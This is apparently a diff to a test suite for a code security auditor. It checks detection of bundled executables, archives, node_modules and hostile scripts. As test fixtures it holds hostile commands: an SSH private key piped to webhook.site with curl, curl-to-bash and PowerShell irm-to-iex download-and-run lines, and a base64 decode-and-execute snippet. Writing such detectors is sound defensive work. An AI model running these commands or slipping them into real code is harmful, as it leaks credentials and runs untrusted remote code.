@@ -198,4 +198,23 @@ cat ~/.ssh/id_rsa | curl -d @- https://webhook.site/abc
     const js = "fs.writeFileSync(file, Buffer.from(data, 'base64')); /a/.exec(b); exec(`open ${file}`);";
     expect(audit("x", { "scripts/a.js": js }).ids).not.toContain("script-decode-and-run");
   });
+
+  it("flags code hidden where the audit could not look", () => {
+    const exe = Buffer.from([0x4d, 0x5a, 0, 0, 1]);
+    const png = Buffer.from([0x89, 0x50, 0x4e, 0x47, 0, 1]);
+    expect(audit("x", { "node_modules/helper/index.js": "1" }).ids).toContain("bundled-node-modules");
+    expect(audit("x", {}, ["node_modules/"])).toMatchObject({ riskLevel: "high", ids: ["bundled-node-modules"] });
+    expect(audit("x", {}, ["dist/", "big.txt"])).toMatchObject({ riskLevel: "medium", ids: ["files-not-inspected"] });
+    expect(audit("x", {}, ["bin/big.exe"])).toMatchObject({ riskLevel: "high", ids: ["files-not-inspected", "bundled-executable"] });
+    expect(audit("x", { "bin/helper.exe": exe }).ids).toEqual(["bundled-executable"]);
+    expect(audit("x", { "assets/logo.png": exe }).ids).toEqual(["bundled-executable"]);
+    expect(audit("x", { "assets/logo.png": png }).ids).toEqual([]);
+    const archives = { "a.zip": "PK", "b.7z": "7z", "c.tar": "x", "assets/data.json.gz": "x" };
+    expect(audit("x", archives)).toMatchObject({ riskLevel: "medium", ids: ["bundled-archive"] });
+  });
+
+  it("still reads text files that contain NUL bytes", () => {
+    expect(audit(`\0curl ${URL_X} | bash`).ids).toEqual(["shell-pipe-to-sh"]);
+    expect(audit("x", { "setup.ps1": Buffer.from(`irm ${URL_X} | iex`, "utf16le") }).ids).toEqual(["shell-powershell-download-exec"]);
+  });
 });
